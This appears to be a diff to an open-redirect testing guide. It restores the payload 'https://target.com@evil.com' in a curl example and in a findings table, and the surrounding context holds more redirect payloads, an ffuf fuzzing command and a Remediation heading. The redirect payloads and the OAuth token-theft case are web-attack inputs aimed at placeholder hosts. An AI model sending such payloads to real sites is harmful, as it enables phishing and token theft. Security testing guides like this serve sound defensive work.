@@ -49,7 +49,7 @@ curl -v "http://target.com/redirect?url=https://evil.com"
 curl -v "http://target.com/redirect?url=//evil.com"
 
 # URL with @ symbol (userinfo abuse)
-curl -v "http://target.com/redirect?url=https://<EMAIL-REDACTED>"
+curl -v "http://target.com/redirect?url=https://target.com@evil.com"
 
 # Backslash-based redirect
 curl -v "http://target.com/redirect?url=https://evil.com\@target.com"
@@ -174,7 +174,7 @@ ffuf -w open-redirect-payloads.txt -u "http://target.com/redirect?url=FUZZ" -mr 
 | # | Endpoint | Parameter | Payload | Impact |
 |---|----------|-----------|---------|--------|
 | 1 | /login | next | //evil.com | Phishing |
-| 2 | /oauth/authorize | redirect_uri | https://<EMAIL-REDACTED> | Token Theft |
+| 2 | /oauth/authorize | redirect_uri | https://target.com@evil.com | Token Theft |
 | 3 | /logout | return | https://evil.com%00.target.com | Session Redirect |
 
 ### Remediation
